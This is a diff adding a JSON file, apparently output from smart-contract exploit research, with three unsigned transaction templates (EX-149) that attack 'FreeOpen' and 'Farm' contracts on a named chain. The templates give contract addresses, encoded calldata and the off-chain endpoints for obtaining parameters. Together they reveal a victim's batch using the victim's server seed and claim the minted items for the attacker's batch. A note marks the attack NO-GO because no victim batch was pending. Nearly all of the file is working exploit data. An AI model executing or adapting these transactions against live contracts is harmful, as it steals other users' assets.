@@ -1,0 +1,39 @@
+{
+  "ex_id": "EX-149",
+  "chainId": 4663,
+  "network": "Robinhood Chain",
+  "pinnedBlock": 145905804,
+  "note": "Unsigned EOA transaction templates (no keys/signatures). Requires a currently pending third-party FreeOpen batch; pendingCount(FreeOpen)=0 at pinned block. Verdict NO-GO.",
+  "transactions": [
+    {
+      "step": 1,
+      "action": "FreeOpen.open(ownBatchId, crateId, playerSeed, h, keeperSig)",
+      "from": "<SENDER>",
+      "to": "0x76F6DAb224225Ab5F9c7a5C5F14BC34af08aDd29",
+      "value": "0",
+      "gas": "<estimateGas>",
+      "data": "0x6e7b410d0000000000000000000000000000000000000000000000000000143603a9638e0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000c0de1f91b7a50f1fadb39b17f5d4fb68becec7771ab1b96da743b0158822e19be97c00000000000000000000000000000000000000000000000000000000000000a00000000000000000000000000000000000000000000000000000000000000000",
+      "note": "Obtain batchId/h/sig from POST https://robots.farm/commit; crate cost paid from FreeOpen OIL balance."
+    },
+    {
+      "step": 2,
+      "action": "Farm.revealBatch(victimBatchId, victimServerSeed)",
+      "from": "<SENDER>",
+      "to": "0x8F0A83Ef95c253FcEd8fEdC440e70fF378155830",
+      "value": "0",
+      "gas": "<estimateGas>",
+      "data": "0xb756313000000000000000000000000000000000000000000000000000000a1b01d4b1c70000000000000000000000000000000000000000000000000000000000000b0b",
+      "note": "Permissionless once victim serverSeed known from POST /reveal; mints victim drops to FreeOpen."
+    },
+    {
+      "step": 3,
+      "action": "FreeOpen.revealAndClaim(ownBatchId, ownServerSeed, victimItemIds)",
+      "from": "<SENDER>",
+      "to": "0x76F6DAb224225Ab5F9c7a5C5F14BC34af08aDd29",
+      "value": "0",
+      "gas": "<estimateGas>",
+      "data": "0x751340eb0000000000000000000000000000000000000000000000000000143603a9638e000000000000000000000000000000000000000000000000000000000000d00d00000000000000000000000000000000000000000000000000000000000000600000000000000000000000000000000000000000000000000000000000000003000000000000000000000000000000000000000000000000000000003b9aca01000000000000000000000000000000000000000000000000000000003baa0c44000000000000000000000000000000000000000000000000000000003baa0c45",
+      "note": "Transfers FreeOpen whole balance of each supplied item id to batchUser[ownBatchId]=attacker."
+    }
+  ]
+}
